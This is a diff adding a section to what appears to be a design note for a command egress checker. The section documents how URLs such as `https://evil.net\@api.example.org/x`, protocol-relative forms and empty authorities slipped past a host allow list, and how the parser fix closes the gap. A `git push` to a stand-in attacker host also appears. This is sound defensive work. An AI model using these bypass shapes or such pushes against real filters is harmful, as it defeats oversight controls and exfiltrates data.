@@ -1628,6 +1628,27 @@ Two readings, one place: the destination list no longer takes a `@path` token as
 upload argument (`@path`, or the word after `-T` / `--upload-file`) as a file the command reads. `scp` and `rsync` already
 named their source path as a word, which is why they were reported and curl was not.
 
+## A host a client would read differently
+
+The allow list is only as good as the host the check reads out of a URL. Three shapes named no host, or the wrong one, and
+went through a policy that allows `api.example.org`:
+
+| URL | before | after |
+| --- | --- | --- |
+| `https://evil.net\@api.example.org/x` | allowed - the host read as `api.example.org` | PRM-005 on `evil.net` |
+| `//evil.net/x` | nothing - a protocol-relative URL has no scheme to split on | PRM-005 on `evil.net` |
+| `https:///evil.net/x` | nothing - an empty authority gives urlsplit no host at all | PRM-005 on `evil.net` |
+| `https://api.example.org\x`, `//api.example.org/x`, `https://api.example.org` | allowed | allowed |
+| `https://api.example.org\@evil.net/x` | allowed | allowed - a client goes to `api.example.org`, so the check agrees with the client |
+
+A backslash is a slash to every client that follows it, so `evil.net\@api.example.org` is the host `evil.net` with a path
+that starts with `@`; urlsplit reads the same text as userinfo and hands back the allowed host the request never reaches.
+Replacing `\` with `/` before parsing is what makes the check read the URL the way curl does. A protocol-relative URL is
+given the scheme it implies, and an empty authority is read from the path, which is what a client normalises it to.
+
+The last row matters as much as the first: reading the text the most hostile way possible would flag a URL that goes to
+the allowed host, and a check that fires on the safe case is a check that gets switched off.
+
 ## git push is a destination
 
 `git push https://evil.example.net/x` sent the repository to a host outside the policy's allow list and said nothing:
